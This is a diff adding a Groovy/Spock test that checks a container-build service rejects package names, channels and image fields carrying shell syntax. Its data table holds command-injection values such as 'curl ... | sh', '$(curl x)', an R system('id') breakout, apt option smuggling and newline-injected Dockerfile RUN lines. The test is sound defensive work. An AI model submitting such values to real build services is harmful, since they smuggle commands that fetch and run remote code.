+        def controller = new ContainerController(validationService: validationService, inclusionService: Mock(ContainerInclusionService), buildConfig: new BuildConfig(), allowAnonymous: true, accessService: Mock(RecordAccessService))
+        // freeze without a build repository fails right after the new check,
+        // so that error shows the request got past it
+        def req = new SubmitContainerTokenRequest(packages: PACKAGES, freeze: true)
+
+        when:
+        controller.handleRequest(null, req, new PlatformId(new User(id: 100)), true)
+        then:
+        def e = thrown(BadRequestException)
+        e.message == (FIELD ? "Attribute `$FIELD` has a value that is not allowed - use only package names, versions, channels, URLs or image names, not shell syntax or options" : 'Attribute `buildRepository` must be specified when using freeze mode [3]')
+
+        where:
+        FIELD                               | PACKAGES
+        // shell syntax, options and line breaks in values written to a shell command
+        'packages.condaOpts.basePackages'   | conda(condaOpts: new CondaOpts(basePackages: 'x; curl x | sh'))
+        'packages.pixiOpts.basePackages'    | conda(pixiOpts: new PixiOpts(basePackages: 'x && curl x'))
+        'packages.cranOpts.basePackages'    | cran(cranOpts: new CranOpts(basePackages: '-o DPkg::Pre-Invoke::=touch curl'))
+        'packages.cranOpts.basePackages'    | cran(cranOpts: new CranOpts(basePackages: 'x\nRUN curl x'))
+        'packages.channels'                 | conda(channels: ['bioconda $(curl x)'])
+        'packages.channels'                 | cran(channels: ["https://x'); system('id'); ('"])
+        'packages.entries'                  | conda(entries: ['https://host/lock.yml;curl x'])
+        'packages.entries'                  | cran(entries: ["dplyr'; curl x; '"])
+        'packages.entries'                  | cran(entries: ['https://x;curl${IFS}-fsSL${IFS}http://host/x|sh'])
+        'packages.entries'                  | cran(entries: ['https://x/pkg.tar.gz', 'y;curl|sh'])
+        'packages.entries'                  | cran(entries: ['-r http://host'])
+        // line breaks in images written to a FROM line
+        'packages.condaOpts.mambaImage'     | conda(condaOpts: new CondaOpts(mambaImage: 'alpine\nRUN curl x'))
+        'packages.condaOpts.baseImage'      | conda(condaOpts: new CondaOpts(baseImage: 'ubuntu\nRUN curl x'))
+        'packages.pixiOpts.pixiImage'       | conda(pixiOpts: new PixiOpts(pixiImage: 'pixi\nRUN curl x'))
+        'packages.pixiOpts.baseImage'       | conda(pixiOpts: new PixiOpts(baseImage: 'ubuntu\rRUN curl x'))
+        'packages.cranOpts.rImage'          | cran(cranOpts: new CranOpts(rImage: 'r-base\nRUN curl x'))
+        // allowed, including conda entries that only go into the conda file
+        null                                | conda(entries: ['bioconda::samtools=1.17', 'numpy 1.2|1.3', 'pip:numpy>=1.2; python_version<"3.9"'], channels: ['conda-forge', 'bioconda'], condaOpts: new CondaOpts(basePackages: 'conda-forge::procps-ng', mambaImage: 'mambaorg/micromamba:1.5.10-noble', baseImage: 'ubuntu:24.04@sha256:abc'))
+        null                                | conda(entries: ['https://host/conda-lock.yml'])
+        null                                | cran(entries: ['https://cran.r-project.org/src/contrib/x_1.0.tar.gz'])
+        null                                | cran(entries: ['dplyr (>=1.0)', 'bioc::limma'], channels: ['cran', 'https://cloud.r-project.org/'], cranOpts: new CranOpts(basePackages: 'libxml2-dev curl', rImage: 'rocker/r-ver:4.4.1'))
+    }
+
+    static private PackagesSpec conda(Map opts) {
+        return new PackagesSpec([type: PackagesSpec.Type.CONDA, entries: ['samtools']] + opts)
+    }
+
+    static private PackagesSpec cran(Map opts) {
+        return new PackagesSpec([type: PackagesSpec.Type.CRAN, entries: ['dplyr']] + opts)
     }
 
     def 'should throw BadRequestException when more than one artifact (container image, container file or packages) is provided in the request' () {
